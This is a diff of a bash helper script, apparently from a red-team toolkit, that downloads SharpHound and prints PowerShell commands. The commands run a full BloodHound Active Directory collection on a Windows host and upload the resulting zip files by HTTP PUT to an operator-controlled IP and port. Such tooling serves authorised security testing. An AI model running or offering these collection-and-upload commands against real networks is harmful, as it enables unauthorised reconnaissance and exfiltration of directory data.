@@ -6,7 +6,7 @@ download_bloodhound_collector() {
 }
 
 download_sharphound() {
-    local sharphound_version=v2.12.0
+    local sharphound_version=$BLOODHOUND_SHARPHOUND_VERSION
     local sharphound_url="https://github.com/SpecterOps/SharpHound/releases/expanded_assets/$sharphound_version"
     echo "Downloading SharpHound from: $sharphound_download_url" >> $trail_log
     if [[ ! -f "/tmp/sharphound_$sharphound_version.zip" ]]; then    
@@ -15,7 +15,7 @@ download_sharphound() {
     fi
     if [[ ! -f "SharpHound.ps1" ]]; then
         pushd /tmp > /dev/null || exit
-        unzip -u sharphound_$sharphound_version.zip >> "$trail_log"
+        unzip -u -o sharphound_$sharphound_version.zip >> "$trail_log"
         popd > /dev/null || exit
         cp /tmp/SharpHound.ps1 .
     else
@@ -30,7 +30,7 @@ download_sharphound() {
         windows_tempdir="C:\windows\tasks"
     fi
     echo "Invoke-BloodHound -CollectionMethod All -OutputDirectory $windows_tempdir -OutputPrefix 'audit';"
-    echo 'Get-ChildItem -Filter "audit*.zip" -Path '$windows_tempdir' | ForEach-Object { Invoke-WebRequest -Uri "http://'"$http_ip"':'"$http_port"'/$_" -InFile $_.FullName -Method Put };'
+    echo 'Get-ChildItem -Filter "audit*.zip" -Path '$windows_tempdir' | ForEach-Object { Invoke-WebRequest -Uri "http://'"$http_ip"':'"$http_port"'/$_" -InFile $_.FullName -Method Put -UseBasicParsing };'
 }
 
 start_neo4j() {
